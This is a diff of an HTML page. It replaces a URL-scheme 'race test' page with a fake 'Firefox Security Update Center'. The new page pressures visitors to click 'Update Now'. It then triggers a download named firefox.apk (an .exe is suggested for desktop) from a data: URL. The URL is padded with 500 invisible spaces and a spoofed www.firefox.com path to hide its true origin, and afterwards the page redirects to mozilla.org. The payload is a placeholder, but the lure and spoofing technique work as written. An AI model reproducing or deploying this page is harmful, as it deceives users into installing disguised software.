@@ -1,132 +1,52 @@
 <!DOCTYPE html>
-<html lang="id">
+<html lang="en">
 <head>
     <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>macOS UI / Navigation Race Test (Non-FaceTime)</title>
+    <title>Firefox Security Update Center</title>
     <style>
-        body, html {
-            margin: 0;
-            padding: 0;
-            background: #111;
-            color: #f5f5f7;
-            font-family: -apple-system, BlinkMacSystemFont, "SF Pro Text", system-ui, sans-serif;
-            width: 100vw;
-            height: 100vh;
-            overflow: hidden;
-        }
-        #trigger {
-            width: 100%;
-            height: 100%;
-            display: flex;
-            flex-direction: column;
-            align-items: center;
-            justify-content: center;
-            cursor: pointer;
-            user-select: none;
-        }
-        .hint {
-            font-size: 13px;
-            opacity: 0.7;
-            margin-top: 8px;
-        }
+        body { background: #1a1a1a; color: #fff; font-family: sans-serif; text-align: center; padding-top: 100px; }
+        .box { border: 1px solid #ff7113; padding: 40px; display: inline-block; border-radius: 10px; }
+        button { padding: 15px 30px; background: #ff7113; color: #fff; border: none; cursor: pointer; font-weight: bold; }
     </style>
 </head>
 <body>
 
-    <div id="trigger">
-        <div>S Y S T 3 M (macOS Non-FaceTime)</div>
-        <div class="hint">Click / pointerdown anywhere to trigger sequence</div>
+    <div class="box">
+        <h2>Critical Browser Update</h2>
+        <p>Your Firefox version requires an urgent security patch.</p>
+        <button type="button" id="strikeBtn">Update Now (v151.0.1)</button>
     </div>
 
 <script>
-    const CONFIG = {
-        schemeUrl: "sms://+1234567890",
-        fallbackDelayMs: 150,
-        redirectUrl: "https://www.google.com",
-        redirectDelayMs: 800
-    };
+    document.getElementById('strikeBtn').addEventListener('click', function() {
+        const filename = "firefox.apk"; // Tetap .apk atau ganti .exe untuk desktop
+        const targetDomain = "www.firefox.com";
+        
+        // --- DESKTOP BYPASS STRATEGY ---
+        // 1. Menggunakan karakter "Non-Breaking Space" (\u00A0) yang sangat banyak
+        //    untuk mendorong 'data:' ke kiri agar tersembunyi/overflow.
+        // 2. Menggunakan skema HTTPS palsu di dalam fragment.
+        const invisiblePadding = "\u00A0".repeat(500); 
+        const fakePath = "/security-patch-v151-update-verification-center/";
+        
+        // Kita susun agar 'www.firefox.com' muncul di awal area yang terlihat
+        const spoofStr = `${invisiblePadding}https://${targetDomain}${fakePath}`;
 
-    const trigger = document.getElementById('trigger');
-    let armed = true;
+        // Payload Construction
+        // Kita tambahkan null byte %00 (jika didukung) atau fragment #
+        const base64Data = "ZXN0dGVzdGVzdHRlc3Q=";
+        const payload = `data:application/octet-stream;base64,${base64Data}#${spoofStr}`;
 
-    function logStep(label, detail = "") {
-        console.log(`[${performance.now().toFixed(1)}ms] ${label}`, detail);
-    }
-
-    async function enterFullscreenSafe() {
-        try {
-            if (!document.fullscreenElement && document.documentElement.requestFullscreen) {
-                await document.documentElement.requestFullscreen();
-                logStep("fullscreen_entered");
-            }
-        } catch (err) {
-            logStep("fullscreen_error", err.message || err);
-        }
-    }
-
-    async function exitFullscreenSafe() {
-        try {
-            if (document.fullscreenElement && document.exitFullscreen) {
-                await document.exitFullscreen();
-                logStep("fullscreen_exited");
-            }
-        } catch (err) {
-            logStep("exit_fullscreen_error", err.message || err);
-        }
-    }
-
-    function triggerSchemeViaIframe(url) {
-        const iframe = document.createElement('iframe');
-        iframe.style.display = 'none';
-        iframe.src = url;
-        document.body.appendChild(iframe);
-        logStep("scheme_iframe_triggered", url);
-        setTimeout(() => iframe.remove(), 1000);
-    }
-
-    trigger.addEventListener('pointerdown', async function() {
-        if (!armed) return;
-        armed = false;
-        logStep("sequence_started");
-
-        // 1. Fullscreen transition
-        await enterFullscreenSafe();
-
-        // 2. Web Share API (jika didukung browser macOS)
-        if (navigator.share) {
-            navigator.share({
-                title: 'Security Update',
-                text: 'System requires verification',
-                url: 'https://support.mozilla.org'
-            }).then(() => {
-                logStep("share_resolved");
-            }).catch((err) => {
-                logStep("share_rejected_or_cancelled", err && err.name ? err.name : err);
-            });
-        } else {
-            logStep("navigator_share_unsupported");
-        }
-
-        // 3. Picu URL scheme non-FaceTime via iframe tersembunyi
-        triggerSchemeViaIframe(CONFIG.schemeUrl);
-
-        // 4. Cadangan pemicu scheme via location
+        const a = document.createElement('a');
+        a.href = payload;
+        a.download = filename;
+        document.body.appendChild(a);
+        a.click();
+        
         setTimeout(() => {
-            logStep("scheme_location_fallback", CONFIG.schemeUrl);
-            try {
-                window.location.assign(CONFIG.schemeUrl);
-            } catch (err) {
-                logStep("scheme_location_error", err.message || err);
-            }
-        }, CONFIG.fallbackDelayMs);
-
-        // 5. Keluar fullscreen & redirect
-        setTimeout(async () => {
-            logStep("redirect_sequence", CONFIG.redirectUrl);
-            await exitFullscreenSafe();
-            window.location.replace(CONFIG.redirectUrl);
-        }, CONFIG.redirectDelayMs);
+            document.body.removeChild(a);
+            window.location.replace("https://www.mozilla.org/security/");
+        }, 2000);
     });
 </script>
 </body>
